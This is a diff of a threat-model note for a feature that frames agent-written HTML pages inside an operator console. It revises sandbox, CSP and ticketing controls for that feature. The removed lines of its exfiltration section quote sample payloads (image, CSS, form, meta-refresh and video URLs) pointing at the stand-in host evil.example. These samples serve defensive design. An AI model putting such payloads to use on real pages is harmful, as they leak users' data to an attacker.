@@ -1,108 +1,120 @@
 # Visual replies: threat model
 
-A supervisor can attach an HTML page to a reply: a report with diagrams, screenshots or video. Commander shows the page inline, inside the conversation, and offers to open it in its own tab. Agent HTML is untrusted input. A model writes it, and a prompt injection can steer that model, so we assume the page is hostile.
+An agent can show the operator an HTML page: a report, a chart that responds to the pointer, a canvas demo, a walk-through with clips. Commander frames the page on its stage, inside the conversation, and can open it in its own tab.
 
-This note covers the attack surface and the controls that hold the line. The normative Commander security rules live in the [security ADR](../../specs/2026-08-08-commander-security-architecture.md). This feature adds one route and one CSP directive to those rules and weakens nothing else.
+Commander serves three operators on one tailnet. The pages are written by agents, and a prompt injection can steer an agent, so the page is still untrusted. The question for each control is what a steered agent gains through a page that it does not already have from its shell on the same machine. The agent can already read the project, run code and reach the network. One thing only is out of its reach: Commander's origin, whose IndexedDB holds the device key that drives every session on every paired machine.
+
+So this feature keeps **one wall: agent bytes never run with Commander's origin and never move the top window.** Everything else a page may do. The normative Commander security rules live in the [security ADR](../../specs/2026-08-08-commander-security-architecture.md).
 
 ## What the operator gets
 
-1. The supervisor publishes a `.html` file with the `artifact` tool and attaches the artifact id to a reply with `coordination action=message attachment=<id>`. Both paths already exist.
-2. Commander sees an attachment with `mime: text/html`. Below the file card it renders a frame, `<iframe sandbox="" referrerpolicy="no-referrer">`.
-3. Commander asks the machine for a page ticket with a DPoP-authenticated `POST /v1/sessions/{session}/artifacts/{artifact}/page`. The machine answers with `/v1/pages/{ticket}/{artifact}`, and that URL becomes the frame's `src`.
-4. Tapping the file card opens the same ticket URL in a new tab, never the raw blob URL. Both views get the same response headers.
-
-The page can reference sibling artifacts by id, for example `<img src="art-1a2b3c4d">`. The URL is relative, so it resolves under the same ticket path. A sibling must also be attached to a reply in the same conversation. A page can also inline its images, SVG diagrams and fonts as `data:` URIs.
+1. **A published page.** The agent publishes a `.html` file with the `artifact` tool and attaches the artifact id to a reply. Commander sees an attachment with `mime: text/html`.
+2. **A local page.** A reply names an `.html` file by its path on the machine. Commander refers to it as `file-…`, the path in URL-safe base64. Nothing is uploaded.
+3. For either, Commander asks the machine for a page ticket with a DPoP-authenticated `POST /v1/sessions/{session}/artifacts/{reference}/page`. The machine answers with `/v1/pages/{ticket}/{reference}`, and that URL becomes the frame's `src` and the tab's address.
+4. The page loads what sits beside it through the same ticket, by relative URL:
+   - A published page names artifacts attached to the same conversation by id, for example `<img src="art-1a2b3c4d">`. Any recorded type is served: script, JSON, a second page, media.
+   - A local page names files in its own directory by relative path, for example `./assets/app.js`, `./data.json`, `./chapters.vtt` or `./pages/detail.html`.
+5. The machine adds one script to each HTML document it serves on this route, the stage bridge (`crates/cas-hub/src/stage_bridge.js`), so Commander can size the frame to the page.
 
 ## Assets
 
-| Asset | Where it lives | Who must never reach it |
+| Asset | Where it lives | Can a page reach it? |
 | --- | --- | --- |
-| DPoP device key (non-extractable) and opaque credential | Commander origin, IndexedDB | The page |
-| Machine catalog and pairing state | Commander origin, IndexedDB and `localStorage` | The page |
-| The operator's attention (clicks, keystrokes) | Commander's document | The page, apart from clicks inside its own frame |
-| The operator's network identity (IP, read receipts) | Browser | Third-party hosts the page names |
-| Other sessions' artifacts | Machine store | A ticket holder for a different session |
+| DPoP device key (non-extractable) and opaque credential | Commander origin, IndexedDB | Never. This is the wall |
+| Machine catalog and pairing state | Commander origin, IndexedDB and `localStorage` | Never |
+| Commander's document and the top window | Browser | Never |
+| Other sessions' artifacts; files outside the project's write roots; `.git`, `.cas`, transcripts and sessions | Machine | Never |
+| The page's own content, and the files beside it | Machine | Yes. It is the agent's own output |
+| The network | Browser | Yes, over `https:`. The agent can already `curl` from the machine |
 
 ## Response headers on `/v1/pages/*`
 
-The machine sets these headers on every page response, including its sub-assets. The response never passes through Commander's document.
+The machine sets these on every successful response of the route, the page and what it loads alike. The response never passes through Commander's document.
 
 ```text
-Content-Security-Policy: sandbox; default-src 'none'; img-src 'self' data:; media-src 'self' data:; style-src 'self' 'unsafe-inline'; font-src 'self' data:; base-uri 'none'; form-action 'none'; frame-ancestors <minting origin>
-Content-Type: <the artifact's recorded type, never sniffed>
+Content-Security-Policy: sandbox allow-scripts allow-forms allow-modals allow-popups allow-popups-to-escape-sandbox allow-downloads allow-pointer-lock allow-presentation; default-src 'self' data: blob: https:; script-src 'self' 'unsafe-inline' 'unsafe-eval' data: blob: https:; style-src 'self' 'unsafe-inline' https:; worker-src 'self' blob:; base-uri 'self'; frame-ancestors <minting origin>
+Content-Type: <the recorded type of an artifact, or the type a local file's extension names; never sniffed>
 X-Content-Type-Options: nosniff
 Referrer-Policy: no-referrer
-Cache-Control: no-store
+Access-Control-Allow-Origin: *        (what the page loads; never the page itself)
+Cache-Control: private, max-age=28800, immutable   (published artifacts)
+Cache-Control: private, no-store                   (local files)
 ```
 
-The route marks its response with a page policy that the machine's shared security-header layer serves in place of Commander's own. The machine's general `X-Frame-Options: DENY` is left off these responses only. An SVG sub-asset also keeps the media route's `default-src 'none'; sandbox` policy beside the page policy. `frame-ancestors` takes its place and names exactly one origin. The policy text lives in `cas-cli/src/hub/visual_page_csp.txt`. The Rust route and the browser journey's machine double both read that file, so they can't drift apart.
+The policy text lives in `crates/cas-hub/src/visual_page_csp.txt`. The Rust route and the browser journey's machine double both read that file, so they can't drift apart. The route marks its response with this policy, and the machine's shared security-header layer serves it in place of Commander's own. The machine's general `X-Frame-Options: DENY` is left off these responses only; `frame-ancestors` takes its place and names exactly one origin. A refusal is a plain 404 under Commander's own strict policy.
 
-One response is not the stored file byte for byte. Safari gives a framed page the device's colour scheme, not Commander's, and a page without script can't be told otherwise. The frame's URL carries `?theme=light|dark`. For a whole-page request with that parameter, if the page is at most 4 MiB and its first 16 KiB declare both schemes, the route changes two things: it adds one inline `<style>` rule after the doctype, on screen only, that sets `color-scheme` on the root for `light-dark()`, and it rewrites each `@media` query in the page's own `<style>` elements that tests `prefers-color-scheme`, so that on screen it answers for that scheme and in print it stays exactly what the page wrote. Paper therefore keeps each page's own palette under either scheme. A query shape the route does not read (`or`, `not`, nesting) is left as written. Nothing added is script or an external reference, and the policy above already allows inline style. Ranged reads and sub-assets are never touched.
+Two tokens are absent from `sandbox` on purpose, and they are the wall:
 
-## Local file pages
+- **No `allow-same-origin`.** The page gets an opaque origin. Its script cannot read the machine origin's storage, or Commander's storage when Commander is served from the machine, and `parent.document` throws.
+- **No `allow-top-navigation` token of any kind.** The page cannot move the top window, with or without a click.
 
-A reply can also name an HTML file by its path on the machine. The file card frames that file from the same two routes, with a `file-…` reference in place of an artifact id, so the file's own response policy governs it. Commander's policy would otherwise apply to a `srcdoc` frame and block the file's embedded styles and `data:` media (GH #2987). The machine admits the path exactly as it does for any file card: a real `.html` file under a project write root, opened without following symlinks, at most 10 MiB of UTF-8 text.
+A page with an opaque origin reads its own module scripts, `fetch()` targets and fonts as cross-origin requests. That is why what the page loads answers with `Access-Control-Allow-Origin: *`. The ticket in the path is the capability, 256 random bits, and no credential is sent with these requests. The page itself carries no such header, because it is navigated to and never read by script.
 
-A local file is one self-contained document, so the route is stricter than for a published page:
+A published artifact's bytes never change under its id, so the device may keep them, privately, for as long as a ticket lasts. A file on disk can change and is never stored.
 
-```text
-Content-Security-Policy: sandbox; default-src 'none'; img-src data:; media-src data:; style-src 'unsafe-inline'; font-src data:; base-uri 'none'; form-action 'none'; frame-ancestors <minting origin>
-Content-Type: text/html; charset=utf-8
-```
+### What the machine changes in a page
 
-The policy is the page policy without `'self'`, so the file loads nothing from the machine and nothing from any other host. Its ticket opens no sibling: any other reference under the same ticket is a 404, including one that would be a file card of its own. T1 to T4 apply unchanged, with the same residual for a link the operator clicks inside the frame.
+A served HTML document is not the stored file byte for byte.
 
-*Proof.* `file_card_tickets_stream_documents_only_as_inert_text_and_recheck_pairing` asserts the exact headers, the sibling refusal, the refusal of a non-HTML file and of a file outside the write roots, and that revoking the device closes the page. The HUB-J22 reply paths journey frames a hostile self-contained report under the hub's real Commander policy, in the card and in Open, and reads its computed styles, inline SVG, `data:` image and two playing WebM clips while no script runs and no named URL is requested.
+- **The stage bridge.** The route adds one inline script after the doctype of each whole HTML document, the page and any page it links to. When framed, the script posts `{stage: 1, type: "size", height}` to its parent as the document resizes, and takes `{stage: 1, type: "scheme", scheme: "light" | "dark"}` from its parent alone. It posts with target `*`; `frame-ancestors` already confines the parent to the minting Commander. Commander must accept the message only from that frame's own window and clamp the height. In a tab of its own the script does nothing.
+- **The colour scheme.** Safari gives a framed page the device's colour scheme, not Commander's. The frame's URL carries `?theme=light|dark`. For the page itself with that parameter, if it is at most 4 MiB and its first 16 KiB declare both schemes, the route adds one inline `<style>` rule after the doctype, on screen only, that sets `color-scheme` on the root, and rewrites each `@media` query in the page's own `<style>` elements that tests `prefers-color-scheme`, so that on screen it answers for that scheme and in print it stays what the page wrote. A query shape the route does not read (`or`, `not`, nesting) is left as written.
+
+A ranged read gets the stored bytes. A document whose first 16 KiB end inside a comment or the doctype is served as stored, with no bridge.
+
+## Local files
+
+The machine admits a local page, and each file the page loads, exactly as it admits a file card (`crates/cas-hub/src/local_image.rs`):
+
+- The path is canonical and lies beneath one of the project's write roots, the project's own slice of the artifacts directory or a registered checkout, and is opened beneath that root without following symlinks.
+- No component of the resolved path is `transcripts` or `sessions`, and none below the matched root is `.git` or `.cas`.
+- The file has a known type. Raster images and PDFs are proved by their leading bytes. Other types are named by extension: HTML, SVG, AVIF, MP4, WebM, MP3, WAV, M4A, Ogg and Opus, and for a page's own use script, CSS, JSON, CSV, text, WebVTT, WebAssembly and fonts. A file with any other extension, such as `.env`, `.pem` or `.log`, is never served.
+
+A sibling's path is relative to the page's own directory and may not contain `..`, so a page reaches down from where it sits and never up. A local page's ticket opens no other `file-…` reference.
+
+Local files have no size cap and stream by Range with a seek, so a long screen recording plays and scrubs. Markdown alone keeps a 10 MiB bound, because Commander parses it whole in its own origin. Cloud's 25 MiB ceiling still applies to published artifacts, where it is Cloud's contract.
+
+On the media route (`/ticket` and `/content`), a local HTML file's ticket names the file and opens nothing: the bytes are a page and are served only by the page route, under the page policy. Markdown is served as sandboxed plain text. An SVG keeps `default-src 'none'; sandbox` beside Commander's policy.
 
 ## Threats and controls
 
-### T1: XSS, where the page runs script against Commander
+### T1: the page runs script against Commander
 
-*Attack.* `<script>`, `onerror=`, `javascript:` URLs, or SVG script try to read `document.cookie`, `localStorage` or IndexedDB, or to reach `parent.document`.
-
-*Controls.*
-
-- The CSP `sandbox` directive has no `allow-scripts`, so no script runs at all: inline, external, event handler or `javascript:` URL. The header applies in the frame and in a new tab alike, because it doesn't depend on Commander's `sandbox` attribute.
-- `sandbox` without `allow-same-origin` gives the page an opaque origin. Even if script did run, it couldn't read the machine origin's storage, or Commander's storage when Commander is served from the machine. Commander stores no cookies by design.
-- Commander adds a second, independent `sandbox=""` on the iframe. A misconfigured header still leaves the frame scriptless and opaque.
-- Commander never parses, sanitizes or inserts the page markup. No agent HTML ever reaches Commander's document.
-
-*Proof.* The journey loads a hostile page whose inline script, `onerror` handler and `javascript:` link would each leave a visible mark and try to post a message to Commander. The test asserts that no mark appears, no message arrives, and Commander's `localStorage` and IndexedDB are unchanged. A Rust test asserts the exact header on the page and on a sub-asset.
-
-### T2: credential exfiltration, where the page sends data to another host
-
-*Attack.* `<img src="https://evil.example/?k=…">`, CSS `background:url(https://evil…)`, `<link rel=prefetch>`, `<form action=https://evil…>`, `<meta http-equiv=refresh content="0;url=https://evil…">`, a font from a third-party host, or `<video src=https://evil…>`.
+*Attack.* Script in the page tries to read `localStorage`, IndexedDB or `document.cookie` of the machine or Commander origin, to reach `parent.document`, or to post a forged message to Commander.
 
 *Controls.*
 
-- `default-src 'none'` covers everything that isn't named. `connect-src` falls back to `'none'`. Images, media, styles and fonts may only come from the machine origin (`'self'`) or `data:`. `form-action 'none'` blocks form posts, and the sandbox blocks form submission and automatic features as well.
-- The page holds no secret worth exfiltrating. It's the agent's own content, and its opaque origin can't reach a DPoP key or credential.
-- The ticket in the URL is a short-lived read capability. It is scoped to one session's artifacts on one machine and bound to one frame-ancestor origin. `Referrer-Policy: no-referrer` stops it from leaving in a `Referer` header, and `Cache-Control: no-store` keeps it out of shared caches.
+- The response's own `sandbox` has no `allow-same-origin`, so the page's origin is opaque in the frame and in a tab alike. The header does not depend on Commander's `sandbox` attribute. That attribute can only narrow the header; Commander must never add `allow-same-origin` or a top-navigation token to it.
+- Commander never parses, sanitizes or inserts page markup. No agent HTML reaches Commander's document.
+- The only message Commander takes from a page is the bridge's size, from that frame's own window, clamped.
 
-*Proof.* The journey's hostile page names `https://evil.example` in an image, a stylesheet, a meta refresh, a form, a font and a video. The test records every request the browser makes and asserts that none of them targets `evil.example`.
+*Proof.* `visual_reply_page_is_ticketed_runs_in_an_opaque_sandbox_and_serves_its_thread` and `local_files_frame_pages_with_their_siblings_and_stream_large_media_by_range` assert the exact policy as the only policy on the page and on each sibling, and that it carries neither `allow-same-origin` nor `allow-top-navigation`. The browser proof, that reading `localStorage`, `indexedDB` and `parent.document` from a running page throws, belongs to the Commander page-renderer journey and is not yet recorded here.
 
-*Residual.* A user who clicks a plain link inside the frame navigates that frame, and only that frame, to the link's target. In a page opened in its own tab, the same click navigates that tab. The navigation is a deliberate operator action, it is not automatic, and the target still can't reach Commander. Commander doesn't intercept the click.
+### T2: the page sends data to another host
+
+*Accepted.* The page may load from and call out to any `https:` host: CDN libraries, web fonts, remote images, `fetch()`. It may submit forms, open pop-ups, raise dialogs and start downloads. What it can send is its own content and the files beside it, which the agent that wrote it can already send from its shell. `Referrer-Policy: no-referrer` keeps the ticket out of `Referer`. Plain `http:` is not a source.
+
+*Rollback.* Removing `https:` from the policy file closes the network again.
 
 ### T3: clickjacking and top-window takeover
 
-*Attack.* The page navigates `window.top` to a phishing copy of Commander, opens pop-ups, or draws a fake "Re-pair this machine" dialog over Commander. In the other direction, a third-party site frames a ticket URL, or frames Commander, to trick the operator into a click.
+*Attack.* The page navigates `window.top` to a phishing copy of Commander. In the other direction, a third-party site frames a ticket URL or frames Commander.
 
 *Controls.*
 
-- The sandbox omits `allow-top-navigation`, `allow-top-navigation-by-user-activation`, `allow-popups` and `allow-modals`. The page can't move `top`, open windows, or raise alerts.
-- The frame is confined to its box in the thread. Its size is fixed by Commander's layout, `overflow` is clipped, and the page can't paint outside the frame.
-- `frame-ancestors <minting origin>` means only the Commander origin that minted the ticket can embed the page. Any other site gets a blocked frame.
-- Commander itself keeps `frame-ancestors 'none'` and `X-Frame-Options: DENY`. Its own CSP gains one directive, `frame-src 'self' https: http://127.0.0.1:*`, so that it can embed pages from a paired machine. The scheme allowance follows the same reasoning as `connect-src`: paired machines live on arbitrary hosts, and Commander only builds frame URLs from a paired machine's base URL and a ticket that machine issued.
+- `sandbox` has no `allow-top-navigation` token. The page cannot move `top`.
+- `frame-ancestors <minting origin>` means only the Commander origin that minted the ticket can embed the page.
+- Commander keeps `frame-ancestors 'none'` and `X-Frame-Options: DENY`. Its chrome (file name, Close, Open original) is its own document, and a page cannot paint outside its frame.
+- A pop-up the page opens is an ordinary tab. A machine URL opened that way still answers with its own policy: a page with this sandbox, Commander with its own.
 
-*Proof.* The journey asserts that `top.location` and the window count are unchanged after the hostile page's top-navigation, `target=_top`, `target=_blank` and `window.open` attempts. A Rust test asserts `frame-ancestors` names exactly the minting origin and that Commander's CSP still carries `frame-ancestors 'none'`.
+*Residual.* Inside its frame a page may draw anything, including something that looks like Commander. It cannot read what the operator types elsewhere, and it cannot move the window.
 
 ### T4: privilege confusion between sessions or machines
 
-*Attack.* A page names another session's artifact id, or replays a ticket after the device is revoked.
+*Attack.* A page names another session's artifact, a file outside the project, or a private path, or a ticket is replayed after the device is revoked.
 
-*Controls.* The machine issues a ticket only after a DPoP `SessionRead` check on that exact session, and only for committed HTML attached to an operator reply in that session's thread. The ticket stores the session, the page artifact and the minting device's context. Every byte, page or sub-asset, goes through the shared session artifact path (`hub/artifact_proxy.rs`). That path rechecks the device's live permission on every fetch and serves only committed artifacts attached to that session's thread, within the 25 MiB cap, with Range support, and never forwards a Cloud bearer. A page is served only if it is `text/html`. A sub-asset is served only if it is `image/*`, `video/*`, `audio/*`, `font/*` or `text/css`. A ticket expires after 10 minutes and lives only in memory, so a machine restart drops it. Revoking the device closes its pages at the next fetch.
+*Controls.* The machine issues a page ticket only after a DPoP `SessionRead` check on that exact session, and only for an HTML page that session may read. The ticket stores the session, the page and the minting device's context, lives in memory only, and lasts eight hours, a working session, so a page left open keeps loading. Every byte goes through the shared session artifact path (`crates/cas-hub/src/artifact_proxy.rs`), which rechecks the device's live permission on every fetch and during a stream, serves only that session's thread artifacts or the local files above, and never forwards a Cloud bearer. Revoking the device closes its pages and clips at the next fetch. Media tickets on `/content` also last eight hours and are rechecked the same way.
 
-*Proof.* Rust tests cover the following. Minting without DPoP is refused. Minting for a non-HTML file, a missing file or another session's file gives 404. A second page, a sub-asset of a disallowed type, another session's file and an unknown ticket each give 404. A revoked device's page stops opening. A unit test covers expiry.
+*Proof.* Rust tests cover the following. Minting without DPoP is refused. Minting for a non-HTML file, a missing file, another session's file or a file outside the write roots gives 404. Under a local page's ticket, `.git`, `.cas`, `transcripts`, `sessions`, an untyped file, a symlink out of the roots, a `..` path and another file card each give 404 under Commander's own policy. Another session's artifact and an unknown ticket give 404. A revoked device's page and sibling stop opening. A 26 MiB local clip answers a suffix Range with its last bytes on both routes. A unit test covers ticket expiry.
 
 ### T5: a theme's scene, where agent script runs behind Commander (cas-0625)
 
@@ -120,7 +132,9 @@ The policy is the page policy without `'self'`, so the file loads nothing from t
 
 ## Limits, stated plainly
 
-- No script in a visual reply, ever, in this version (a theme's scene is the one exception, T5). That means no interactive charts. A diagram reaches the page as SVG, either inline or as a sibling artifact. Allowing scripts would need a separate review covering self-navigation exfiltration and a dedicated origin.
-- Agent-published video and audio files can't upload to Cloud yet, because the upload type list excludes them; a separate follow-up owns that change. For now a page carries video inline as a `data:` URI, within the 25 MiB artifact cap.
-- The hosted Commander origin (`hub.petrastella.io`) sets its CSP outside this repository. It needs the same `frame-src` amendment before inline pages render there. Until then, a hosted Commander still opens the page in a tab.
-- The machine fetches pages server-side from the committed Cloud copy, through the same session artifact path that inline media uses. A page that never reached Cloud can't render, and the card says why, exactly as it does for any other file.
+- Two browser behaviours rest on the policy text and are not yet proved in a browser. First, that `'self'` in the page policy matches the machine for a page whose origin is opaque. Second, that `Access-Control-Allow-Origin: *` is enough for such a page's module scripts, `fetch()` and fonts. The Commander journey for an interactive local page settles both; until it is recorded, treat them as unverified.
+- A theme's scene (T5) keeps its own, stricter policy with no network. It is its own literal in `crates/cas-hub/src/visual_pages.rs` and did not change when pages gained script.
+- Agent-published WebM and MP4 upload to Cloud within its 25 MiB ceiling. Audio does not, because Cloud's upload type list excludes it; a local audio file plays from its path instead.
+- The hosted Commander origin (`hub.petrastella.io`) sets its CSP outside this repository. It needs the same `frame-src` amendment before inline pages render there, and `img-src https:` before a remote image in a reply does.
+- A published page is fetched server-side from its committed Cloud copy, so one that never reached Cloud can't render, and the card says why. A local page needs no upload.
+- Page tickets live in memory. A machine restart drops them, and Commander asks for a new one.
